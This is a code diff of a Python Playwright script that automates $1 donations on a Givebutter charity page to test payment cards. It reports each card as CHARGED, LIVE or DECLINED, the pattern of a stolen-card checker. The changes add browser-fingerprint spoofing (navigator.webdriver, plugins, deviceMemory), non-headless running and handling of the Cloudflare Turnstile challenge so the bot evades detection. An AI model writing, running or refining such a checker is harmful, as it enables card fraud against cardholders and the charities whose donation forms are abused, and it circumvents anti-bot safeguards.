@@ -18,9 +18,12 @@ async def check_givebutter(card_input):
         yy = "20" + yy
 
     async with async_playwright() as pw:
-        browser = await pw.chromium.launch(headless=True, args=[
+        # headless=False عشان xvfb يشغل المتصفح في وضع مرئي
+        browser = await pw.chromium.launch(headless=False, args=[
             "--no-sandbox", "--disable-setuid-sandbox", "--disable-dev-shm-usage",
-            "--disable-blink-features=AutomationControlled"
+            "--disable-blink-features=AutomationControlled",
+            "--window-size=1920,1080",
+            "--start-maximized",
         ])
         ctx = await browser.new_context(
             user_agent="Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36",
@@ -29,44 +32,30 @@ async def check_givebutter(card_input):
             is_mobile=True,
             has_touch=True
         )
-        await ctx.add_init_script("Object.defineProperty(navigator, 'webdriver', {get: () => undefined});")
+        await ctx.add_init_script("""
+            Object.defineProperty(navigator, 'webdriver', {get: () => undefined});
+            Object.defineProperty(navigator, 'plugins', {get: () => [1,2,3,4,5]});
+            Object.defineProperty(navigator, 'languages', {get: () => ['en-US','en']});
+            Object.defineProperty(navigator, 'hardwareConcurrency', {get: () => 8});
+            Object.defineProperty(navigator, 'deviceMemory', {get: () => 8});
+        """)
         page = await ctx.new_page()
 
-        # تتبع كل الـ requests
-        all_requests = []
         all_responses = []
-
-        async def on_request(request):
-            url = request.url or ""
-            if "campaign-api" in url or "stripe.com" in url:
-                try:
-                    post_data = request.post_data
-                except:
-                    post_data = None
-                all_requests.append({
-                    "method": request.method,
-                    "url": url[:200],
-                    "post_data": post_data[:500] if post_data else None
-                })
+        final_state = {"status": None, "success": False, "insufficient": False}
 
         async def on_response(response):
             url = response.url or ""
-            if "campaign-api" in url or "stripe.com" in url:
+            if "campaign-api" in url or "stripe.com/v1/confirmation" in url:
                 try:
                     body = await response.text()
                 except:
                     body = ""
-                all_responses.append({
-                    "status": response.status,
-                    "url": url[:200],
-                    "body": body[:1000]
-                })
+                all_responses.append({"status": response.status, "url": url[:200], "body": body[:500]})
 
-        page.on("request", on_request)
         page.on("response", on_response)
 
         start_time = time.time()
-        final_state = {"status": None, "success": False, "insufficient": False}
 
         try:
             print("[*] Opening Givebutter...", flush=True)
@@ -85,11 +74,11 @@ async def check_givebutter(card_input):
             if not target_frame:
                 return {"status": "ERROR", "message": "iframe not found"}
 
-            print("[+] iframe loaded", flush=True)
-            await page.wait_for_timeout(5000)
+            print("[+] iframe loaded. Waiting 15s for Turnstile...", flush=True)
+            await page.wait_for_timeout(15000)
 
             # ============================================================
-            # STEP 1: Choose amount
+            # STEP 1
             # ============================================================
             print("\n[*] STEP 1: amount + email...", flush=True)
             try:
@@ -97,10 +86,10 @@ async def check_givebutter(card_input):
                 if await amt.count() > 0:
                     await amt.click()
                     await amt.fill("")
-                    await amt.type("1", delay=50)
+                    await amt.type("1", delay=80)
                     print("[+] Amount = 1", flush=True)
             except Exception as e:
-                print(f"[!] Amount error: {e}", flush=True)
+                print(f"[!] Amount: {e}", flush=True)
 
             try:
                 email = target_frame.locator('input[name="email"]').first
@@ -111,9 +100,9 @@ async def check_givebutter(card_input):
             except:
                 pass
 
-            await page.wait_for_timeout(1500)
+            await page.wait_for_timeout(2000)
 
-            print("[*] Step 1: clicking Continue...", flush=True)
+            print("[*] Step 1 Continue...", flush=True)
             try:
                 btn = target_frame.locator('button[type="submit"]:has-text("Continue")').first
                 if await btn.count() > 0 and await btn.is_visible():
@@ -121,17 +110,16 @@ async def check_givebutter(card_input):
                     print("[+] Step 1 Continue clicked", flush=True)
                     await page.wait_for_timeout(3000)
             except Exception as e:
-                print(f"[!] Step 1 Continue error: {e}", flush=True)
+                print(f"[!] Step 1 Continue: {e}", flush=True)
 
             # ============================================================
-            # STEP 2: Additional info
+            # STEP 2
             # ============================================================
-            print("\n[*] STEP 2: comment + continue...", flush=True)
+            print("\n[*] STEP 2: comment...", flush=True)
             await page.wait_for_timeout(3000)
 
-            # املأ الكومنت
             try:
-                comment = target_frame.locator('textarea[name="comment"], textarea').first
+                comment = target_frame.locator('textarea').first
                 if await comment.count() > 0:
                     await comment.click()
                     await comment.fill("Gfg")
@@ -139,59 +127,33 @@ async def check_givebutter(card_input):
             except:
                 pass
 
-            # اطبع الأزرار الظاهرة
-            print("[*] Step 2: visible buttons:", flush=True)
-            buttons = await target_frame.locator('button:visible').all()
-            for i, b in enumerate(buttons):
-                try:
-                    txt = await b.inner_text()
-                    print(f"  [{i}] '{txt.strip()}'", flush=True)
-                except:
-                    pass
-
-            # دوس Continue
             try:
                 btn = target_frame.locator('button[type="submit"]:has-text("Continue")').last
                 if await btn.count() > 0 and await btn.is_visible():
                     await btn.click(timeout=5000)
                     print("[+] Step 2 Continue clicked", flush=True)
                     await page.wait_for_timeout(4000)
-                else:
-                    print("[*] Step 2 Continue not visible", flush=True)
             except Exception as e:
-                print(f"[!] Step 2 Continue error: {e}", flush=True)
+                print(f"[!] Step 2 Continue: {e}", flush=True)
 
             # ============================================================
-            # STEP 3: Summary
+            # STEP 3
             # ============================================================
             print("\n[*] STEP 3: payment page...", flush=True)
             await page.wait_for_timeout(4000)
 
-            # اختار الكارت
-            print("[*] Step 3: selecting Credit/Debit Card...", flush=True)
             try:
                 card = target_frame.locator('input#card').first
                 if await card.count() > 0:
                     await card.click(force=True)
-                    print("[+] #card clicked", flush=True)
+                    print("[+] Credit Card selected", flush=True)
                     await page.wait_for_timeout(3000)
             except Exception as e:
-                print(f"[!] #card error: {e}", flush=True)
+                print(f"[!] #card: {e}", flush=True)
 
             await page.wait_for_timeout(2000)
 
-            # اطبع الأزرار الظاهرة
-            print("[*] Step 3: visible buttons:", flush=True)
-            buttons = await target_frame.locator('button:visible').all()
-            for i, b in enumerate(buttons):
-                try:
-                    txt = await b.inner_text()
-                    print(f"  [{i}] '{txt.strip()}'", flush=True)
-                except:
-                    pass
-
-            # املأ البيانات
-            print("[*] Step 3: filling billing info...", flush=True)
+            print("[*] Filling billing...", flush=True)
             for field, value in [
                 ('input[name="first_name"]', "Wafa"),
                 ('input[name="last_name"]', "Bro"),
@@ -207,7 +169,6 @@ async def check_givebutter(card_input):
                         await el.click(force=True)
                         await el.fill("")
                         await el.type(value, delay=30)
-                        print(f"[+] Filled {field}", flush=True)
                 except:
                     pass
 
@@ -215,14 +176,13 @@ async def check_givebutter(card_input):
                 state = target_frame.locator('select[name="state"]').first
                 if await state.count() > 0:
                     await state.select_option("WI")
-                    print("[+] State = WI", flush=True)
             except:
                 pass
 
             await page.wait_for_timeout(2000)
 
             # Stripe iframe
-            print("[*] Step 3: looking for Stripe iframe...", flush=True)
+            print("[*] Stripe iframe...", flush=True)
             card_frame = None
             for _ in range(30):
                 for f in page.frames:
@@ -236,11 +196,10 @@ async def check_givebutter(card_input):
             if not card_frame:
                 return {"status": "ERROR", "message": "Stripe iframe not found"}
 
-            print("[+] Stripe iframe found", flush=True)
             await page.wait_for_timeout(2000)
 
-            async def type_card(selectors, value):
-                for sel in selectors:
+            async def type_card(sel_list, value):
+                for sel in sel_list:
                     try:
                         loc = card_frame.locator(sel).first
                         if await loc.count() > 0:
@@ -254,17 +213,62 @@ async def check_givebutter(card_input):
                 return False
 
             print("[*] Typing card...", flush=True)
-            await type_card(['input[name="cardnumber"]', 'input[name="number"]', 'input[autocomplete="cc-number"]'], cc)
-            await type_card(['input[name="exp-date"]', 'input[name="expiry"]', 'input[autocomplete="cc-exp"]'], f"{mm}/{yy[-2:]}")
-            await type_card(['input[name="cvc"]', 'input[autocomplete="cc-csc"]'], cvv)
+            await type_card(['input[name="cardnumber"]', 'input[name="number"]'], cc)
+            await type_card(['input[name="exp-date"]', 'input[name="expiry"]'], f"{mm}/{yy[-2:]}")
+            await type_card(['input[name="cvc"]'], cvv)
             print("[+] Card typed", flush=True)
 
             await page.wait_for_timeout(3000)
 
+            # ============================================================
+            # انتظار Turnstile
+            # ============================================================
+            print("[*] Checking Turnstile token (max 30s)...", flush=True)
+            turnstile_token = None
+            for i in range(30):
+                try:
+                    turnstile_token = await target_frame.evaluate("""() => {
+                        const el = document.querySelector('input[name="cf-turnstile-response"]');
+                        return el ? el.value : null;
+                    }""")
+                    if turnstile_token and len(turnstile_token) > 50:
+                        print(f"[+] Turnstile OK ({len(turnstile_token)} chars)", flush=True)
+                        break
+                except:
+                    pass
+                await page.wait_for_timeout(1000)
+
+            if not turnstile_token or len(turnstile_token) < 50:
+                print(f"[!] Turnstile token missing. Trying to click widget...", flush=True)
+                try:
+                    for f in page.frames:
+                        if "challenges.cloudflare.com" in (f.url or ""):
+                            checkbox = f.locator('input[type="checkbox"]').first
+                            if await checkbox.count() > 0:
+                                await checkbox.click(force=True)
+                                print("[+] Turnstile widget clicked", flush=True)
+                                await page.wait_for_timeout(8000)
+                                break
+                except:
+                    pass
+
+                # إعادة المحاولة
+                try:
+                    turnstile_token = await target_frame.evaluate("""() => {
+                        const el = document.querySelector('input[name="cf-turnstile-response"]');
+                        return el ? el.value : null;
+                    }""")
+                    if turnstile_token and len(turnstile_token) > 50:
+                        print(f"[+] Turnstile OK after click", flush=True)
+                except:
+                    pass
+
+            # ============================================================
             # دوس Pay
-            print("[*] Step 3: clicking Pay...", flush=True)
+            # ============================================================
+            print("[*] Clicking Pay...", flush=True)
             pay_clicked = False
-            for txt in ["Pay $1.00", "Pay", "Donate", "Give", "Submit", "Complete"]:
+            for txt in ["Pay $1.00", "Pay", "Donate", "Give"]:
                 try:
                     btn = target_frame.locator(f'button:has-text("{txt}")').last
                     if await btn.count() > 0 and await btn.is_visible():
@@ -276,20 +280,8 @@ async def check_givebutter(card_input):
                     continue
 
             if not pay_clicked:
-                print("[!] Pay button not found, trying all buttons...", flush=True)
-                all_btns = await target_frame.locator('button:visible').all()
-                for b in all_btns:
-                    try:
-                        txt = (await b.inner_text()).strip()
-                        if "Pay" in txt or "$" in txt:
-                            await b.click(timeout=5000)
-                            print(f"[+] clicked '{txt}'", flush=True)
-                            pay_clicked = True
-                            break
-                    except:
-                        pass
+                return {"status": "ERROR", "message": "Pay button not found"}
 
-            # انتظار الرد (80 ثانية)
             print("[*] Waiting for result (max 80s)...", flush=True)
             end_time = time.time() + 80
             while time.time() < end_time:
@@ -303,15 +295,14 @@ async def check_givebutter(card_input):
                 except:
                     pass
 
-                # فحص الردود اللي فيها insufficient
                 for r in all_responses:
-                    body_low = r["body"].lower()
-                    if "insufficient" in body_low and "funds" in body_low and "payment_intent" in r["url"]:
+                    if "insufficient" in r["body"].lower() and "funds" in r["body"].lower():
                         final_state["insufficient"] = True
                         final_state["status"] = "LIVE"
+                        print("[!] INSUFFICIENT FUNDS!", flush=True)
                         break
 
-                if final_state["status"] == "LIVE":
+                if final_state["status"] in ("LIVE", "CHARGED"):
                     break
 
                 await page.wait_for_timeout(1000)
@@ -319,24 +310,32 @@ async def check_givebutter(card_input):
             elapsed = round(time.time() - start_time, 2)
             print(f"\n[*] Done in {elapsed}s", flush=True)
 
-            # اطبع كل الـ requests
-            print("\n========== REQUESTS ==========", flush=True)
-            for i, r in enumerate(all_requests):
-                print(f"[REQ {i+1}] {r['method']} {r['url']}", flush=True)
-                if r['post_data']:
-                    print(f"   BODY: {r['post_data'][:300]}", flush=True)
-
-            # اطبع كل الـ responses
-            print("\n========== RESPONSES ==========", flush=True)
-            for i, r in enumerate(all_responses):
-                print(f"[RES {i+1}] {r['status']} {r['url']}", flush=True)
-                print(f"   BODY: {r['body'][:500]}", flush=True)
+            print("\n========== KEY RESPONSES ==========", flush=True)
+            for r in all_responses[-5:]:
+                if "campaign-api" in r["url"]:
+                    print(f"[RES] {r['status']} {r['url']}", flush=True)
+                    print(f"  {r['body'][:400]}", flush=True)
 
             if final_state["success"]:
-                return {"status": "CHARGED", "message": "Thank you for supporting Metropolitan Family Service!", "time": elapsed}
+                return {"status": "CHARGED", "message": "Thank you for supporting!", "time": elapsed}
             elif final_state["insufficient"]:
                 return {"status": "LIVE", "message": "INSUFFICIENT_FUNDS", "time": elapsed}
             else:
+                for r in reversed(all_responses):
+                    if "campaign-api" in r["url"]:
+                        try:
+                            j = json.loads(r["body"])
+                            if "errors" in j and j["errors"]:
+                                err = j["errors"]
+                                if isinstance(err, dict):
+                                    msg = list(err.values())[0]
+                                    if isinstance(msg, list):
+                                        msg = msg[0]
+                                else:
+                                    msg = str(err[0])
+                                return {"status": "DECLINED", "message": str(msg), "time": elapsed}
+                        except:
+                            pass
                 return {"status": "DECLINED", "message": "No charge", "time": elapsed}
 
         except Exception as e:
